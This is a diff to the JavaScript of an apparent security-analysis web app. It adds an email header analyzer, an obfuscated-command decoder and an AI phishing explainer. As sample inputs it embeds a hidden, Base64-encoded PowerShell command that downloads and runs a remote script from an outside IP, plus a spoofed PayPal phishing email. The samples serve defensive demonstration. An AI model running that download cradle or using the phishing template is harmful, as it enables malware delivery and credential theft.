@@ -301,6 +301,9 @@
     else if (v === "alerts") node = alertsView();
     else if (v === "investigate") node = investigateView(state.alertId);
     else if (v === "ioc") node = iocView();
+    else if (v === "email") node = emailView();
+    else if (v === "decode") node = decodeView();
+    else if (v === "phish") node = phishView();
     else node = chatView();
     stage.replaceChildren(node);
   }
@@ -676,7 +679,7 @@
   function iocResult(r) {
     const score = Math.max(0, Math.min(100, Number(r.risk_score) || 0));
     const v = r.verdict || "";
-    const color = /Malicious|High Risk/.test(v) ? "var(--crit)" : /Suspicious/.test(v) ? "var(--med)" : v === "Invalid" ? "var(--dim)" : "var(--ok)";
+    const color = /Malicious|High Risk|Phishing/.test(v) ? "var(--crit)" : /Suspicious/.test(v) ? "var(--med)" : v === "Invalid" ? "var(--dim)" : "var(--ok)";
     const arcLen = Math.PI * 62;
     const g = svg("svg", { class: "gauge", viewBox: "0 0 160 100", role: "img", "aria-label": `Risk score ${score} of 100` });
     g.append(svg("path", { d: "M18 88 A62 62 0 0 1 142 88", stroke: "var(--harbor)" }));
@@ -692,6 +695,121 @@
       title, h("div", { class: "val-str", text: r.value }),
       h("ul", null, (r.reasons || []).map(x => h("li", { text: x }))),
       details.length ? h("div", { class: "kv" }, details.map(([k, v]) => h("span", null, h("b", { text: humanize(k) }), String(v)))) : null));
+  }
+
+  // ------------------------------------------------------- analysis tools
+  const PHISH_EXAMPLE = `From: "PayPal Security" <support@paypa1-alerts.xyz>
+Reply-To: help.desk@gmail.com
+Subject: Urgent: your account will be suspended, verify your password
+Authentication-Results: mx.example.com; spf=fail; dkim=none; dmarc=fail
+Received: from [185.201.10.50] by mx.example.com
+Content-Type: text/html
+
+<html><body>Final notice! Your account will be locked. <a href="http://paypa1-alerts.xyz/login">https://www.paypal.com/verify</a> Act now to confirm your account.</body></html>`;
+  const DECODE_EXAMPLE = "powershell.exe -NoP -W Hidden -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8ANAA1AC4AMQA1ADUALgAyADAANQAuADIAMwAzAC8AcABhAHkAbABvAGEAZAAuAHAAcwAxACcAKQA=";
+
+  function toolView(o) {
+    const ta = h("textarea", { class: "tool-input", rows: 10, maxLength: o.max, spellcheck: false, placeholder: o.placeholder, attrs: { "aria-label": o.title } });
+    const out = h("div");
+    const needsLogin = () => o.ai && !canAI();
+    const btn = h("button", { class: "btn btn-signal", type: "submit", text: needsLogin() ? "Sign in to explain" : o.button });
+    const ex = h("button", { class: "btn btn-quiet btn-sm", type: "button", text: "Load example", onclick: () => { ta.value = o.example; ta.focus(); } });
+    const clear = h("button", { class: "btn btn-quiet btn-sm", type: "button", text: "Clear", onclick: () => { ta.value = ""; out.replaceChildren(); ta.focus(); } });
+    const form = h("form", { class: "card tool-form", novalidate: true }, ta,
+      h("div", { class: "tool-actions" }, h("div", null, ex, clear), btn),
+      h("p", { class: "status", text: o.note }));
+    form.addEventListener("submit", async e => {
+      e.preventDefault();
+      if (needsLogin()) { openLogin(); return; }
+      const text = ta.value.trim();
+      if (!text) { ta.focus(); return; }
+      btn.disabled = true; btn.replaceChildren(h("span", { class: "spin" }), o.busy);
+      try { out.replaceChildren(o.render(await api(o.endpoint, { method: "POST", json: { text } }))); }
+      catch (err) { toast(err.message, "err"); }
+      finally { btn.disabled = false; btn.textContent = needsLogin() ? "Sign in to explain" : o.button; }
+    });
+    return h("div", { class: "view" },
+      h("div", { class: "view-head" }, h("div", null, h("h3", { text: o.title }), h("p", { text: o.sub }))),
+      form, out);
+  }
+
+  const section = (title, ...kids) => h("div", { class: "card tool-sec" }, h("h4", { text: title }), ...kids);
+  const pillFor = (v) => h("span", { class: "pill " + (/Malicious|High Risk|Phishing/.test(v) ? "pill-bad" : /Suspicious/.test(v) ? "pill-warn" : "pill-ok"), text: v });
+  const codeBlock = (t) => h("pre", { class: "codeblock", text: t });
+
+  function emailView() {
+    return toolView({
+      title: "Email analyzer",
+      sub: "Paste an email with its full headers to check the sender, SPF/DKIM/DMARC, links and attachments. Nothing is opened or sent anywhere.",
+      placeholder: "Paste the raw email here (in Gmail: ⋮ > Show original; in Outlook: File > Properties > Internet headers)",
+      example: PHISH_EXAMPLE, max: 200000, button: "Analyze email", busy: "Analyzing",
+      note: "Headers give the best results. A body alone also works, with fewer checks.",
+      endpoint: "/api/tools/email", render: emailResult,
+    });
+  }
+
+  function emailResult(r) {
+    const d = r.details || {};
+    const auth = d.authentication || {};
+    const kids = [iocResult({ value: r.value, verdict: r.verdict, risk_score: r.risk_score, reasons: r.reasons, details: {} })];
+    kids.push(section("Sender and authentication",
+      h("div", { class: "chips" }, ["spf", "dkim", "dmarc"].map(k => h("span", { class: "pill " + (auth[k] === "pass" ? "pill-ok" : (auth[k] === "none" || !auth[k]) ? "pill-na" : "pill-bad"), text: `${k.toUpperCase()}: ${auth[k] || "none"}` }))),
+      h("div", { class: "kv" }, [["From", d.from], ["Reply-To", d.reply_to], ["Return-Path", d.return_path], ["Subject", d.subject], ["Mail hops", d.hops]]
+        .filter(([, v]) => v !== undefined && v !== "" && v !== null).map(([k, v]) => h("span", null, h("b", { text: k }), String(v))))));
+    if ((d.origin_ips || []).length) kids.push(section("Servers the mail passed through", h("div", { class: "chips" }, d.origin_ips.map(ip => h("span", { class: "pill pill-na", text: ip })))));
+    if ((d.links || []).length) {
+      kids.push(section(`Links found (${d.link_count})`, h("ul", { class: "tool-list" }, d.links.map(l =>
+        h("li", null, pillFor(l.verdict), h("code", { text: l.url }), h("small", { text: (l.reasons || []).join(" · ") }))))));
+    }
+    if ((d.attachments || []).length) kids.push(section("Attachments", h("ul", { class: "tool-list" }, d.attachments.map(a => h("li", null, h("code", { text: a.filename }), h("small", { text: a.content_type }))))));
+    return h("div", null, ...kids);
+  }
+
+  function decodeView() {
+    return toolView({
+      title: "Command decoder",
+      sub: "Paste an obfuscated command or script. Defynex peels off Base64, PowerShell -EncodedCommand, hex and other layers and shows what it really does. Nothing is ever run.",
+      placeholder: "e.g. powershell.exe -NoP -W Hidden -Enc SQBFAFgAIAAo…",
+      example: DECODE_EXAMPLE, max: 200000, button: "Decode", busy: "Decoding",
+      note: "Safe to use on malware samples: the text is only decoded, never executed.",
+      endpoint: "/api/tools/decode", render: decodeResult,
+    });
+  }
+
+  function decodeResult(r) {
+    const reasons = (r.findings || []).map(f => `${f.title}${f.mitre ? " (" + f.mitre + ")" : ""}`);
+    const kids = [iocResult({ value: r.decoded ? `${r.layers.length} layer${r.layers.length === 1 ? "" : "s"} decoded` : "No encoding found", verdict: r.verdict, risk_score: r.risk_score, reasons: reasons.length ? reasons : ["No known malicious patterns found."], details: {} })];
+    if ((r.layers || []).length) {
+      kids.push(section("Decoding steps", ...r.layers.map((l, i) => h("div", { class: "layer" }, h("b", { text: `Step ${i + 1}: ${l.kind}` }), codeBlock(l.output)))));
+    }
+    kids.push(section(r.decoded ? "Final decoded command" : "Command (unchanged)", codeBlock(r.final || "")));
+    if ((r.findings || []).length) {
+      kids.push(section("What it does (MITRE ATT&CK)", h("ul", { class: "tool-list" }, r.findings.map(f =>
+        h("li", null, h("b", { text: f.title }), f.mitre ? h("code", { text: f.mitre + " " + (f.technique || "") }) : null, f.match ? h("small", { text: "matched: " + f.match }) : null)))));
+    }
+    if ((r.iocs || []).length) {
+      kids.push(section("Indicators found", h("ul", { class: "tool-list" }, r.iocs.map(i => h("li", null, pillFor(i.verdict), h("code", { text: i.value }), h("small", { text: i.type.toUpperCase() + " · risk " + i.risk_score }))))));
+    }
+    return h("div", null, ...kids);
+  }
+
+  function phishView() {
+    return toolView({
+      title: "AI phishing explainer",
+      sub: "Not sure if a message is a scam? Paste it and get a plain-language answer and what to do next.",
+      placeholder: "Paste the suspicious email, SMS or chat message here",
+      example: PHISH_EXAMPLE, max: 8000, button: "Explain this message", busy: "Thinking", ai: true,
+      note: "Free with an account. Your message is analysed for this answer only; it is not saved.",
+      endpoint: "/api/tools/phishing-explain", render: phishResult,
+    });
+  }
+
+  function phishResult(r) {
+    const tag = h("span", { class: "tag", text: r.ai_generated ? "AI explanation" : "Automatic explanation" });
+    return h("div", null,
+      iocResult({ value: r.value, verdict: r.verdict, risk_score: r.risk_score, reasons: r.reasons, details: {} }),
+      section("In plain words", tag, h("p", { class: "explain", text: r.explanation })),
+      section("What to do", h("ol", { class: "tool-list" }, (r.what_to_do || []).map(x => h("li", { text: x })))));
   }
 
   // ------------------------------------------------- hero: attack-chain board
